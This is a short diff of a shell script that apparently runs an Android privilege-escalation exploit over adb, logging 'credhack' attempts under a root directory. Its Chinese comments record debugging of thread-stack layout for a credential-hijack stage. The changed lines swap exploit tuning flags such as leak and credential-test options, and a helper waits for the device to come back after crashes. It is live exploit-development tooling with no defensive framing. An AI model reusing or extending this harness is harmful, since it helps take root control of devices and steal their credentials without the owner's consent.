@@ -13,7 +13,7 @@ LOG=tmp/root/credhack_attempts.log
 # ★A672a 回退：最小环境会改变 W 线程栈布局 ⇒ 盖章几何失配（实测三连 stamp-loss）。
 #   盖章几何与开关集强耦合，保留 stage7 的原始 ENVS，仅过滤已证有害的四个。
 BASE="$(grep -oP 'ENVS="\K[^"]+' tmp/root/stage7.sh | tr ' ' '\n' | grep -vE '^G12_(T2_DELAY|CREDHIJACK|OWNER_TASK|LM_WAITER)' | tr '\n' ' ')"
-E="$BASE G12_T2_DELAY=0 G12_STAMP_REPEAT=8 G12_MC_IF=wlan0 G12_LZ_SEL=1 G12_WATCH_UID=1 G12_WATCH_SEL=1 G12_LM_FAKE2=1 G12_TREE_ROOT=1 G12_SAFE_DEFAULT=1 G12_MMAP_EV=1 G12_FV_LONG=1"
+E="$BASE G12_T2_DELAY=200 G12_MC_IF=wlan0 G12_LEAK_X8=1 G12_WATCH_UID=1 G12_CREDTEST2=1 G12_LM_FAKE2=1 G12_TREE_ROOT=1 G12_SAFE_DEFAULT=1 G12_MMAP_EV=1 G12_FV_LONG=1"
 wait_dev() { local i U; for i in $(seq 1 60); do adb connect $DEV >/dev/null 2>&1
   U=$(timeout 6 adb -s $DEV shell 'cut -d. -f1 /proc/uptime' 2>/dev/null|tr -d '\r')
   [ -n "$U" ] && [ "$U" -gt ${MINUP:-130} ] 2>/dev/null && { echo "up=$U"; return 0; }; sleep 15; done; return 1; }
